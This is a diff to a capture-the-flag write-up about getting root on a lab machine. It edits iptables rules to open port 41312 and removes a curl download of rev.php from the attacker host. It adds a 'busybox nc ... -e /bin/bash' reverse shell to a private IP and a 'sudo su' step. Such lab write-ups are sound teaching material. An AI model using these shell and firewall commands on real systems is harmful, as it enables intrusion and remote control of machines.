@@ -369,11 +369,13 @@ Next, let's remove iptables restriction first,
 ```
 sudo /usr/sbin/iptables -L --line-numbers
 
-sudo /usr/sbin/iptables -D 1
+sudo /usr/sbin/iptables -D INPUT 1
 
 sudo /usr/sbin/iptables -I INPUT -p tcp --dport 41312 -j ACCEPT
 ```
 ![24](24.png)
+
+
 
 ## root
 Next, check port 41312,
@@ -386,30 +388,18 @@ and visited link `/cgi-bin/5UP3r53Cr37.py?key=48pfPHUrj4pmHzrC&iv=VZukhsCo8TlTXO
 ![27](27.png)
 
 bash reverse shell didnt worked so. Next, 
-```
-curl 192.168.169.31:3000/rev.php -o ./rev.php
-```
 
 and tried different shells from : https://www.revshells.com/
 and got revershell with `busybox`.
+```
+busybox nc 192.168.169.31 9001 -e /bin/bash
+```
 ![29](29.png)
 
 And some check i found that we can run any command as root,
 ![28](28.png)
 
-So as root change root password to get root shell.
-
-
-
-
-
-
-
-Binary
-Pkexec binary found at: /usr/bin/pkexec
-Pkexec binary has SUID bit set!
--rwsr-xr-x 1 root root 31032 Feb 21  2022 /usr/bin/pkexec
-pkexec version 0.105
+So done `sudo su` and root shell and root flag.
 
 
 
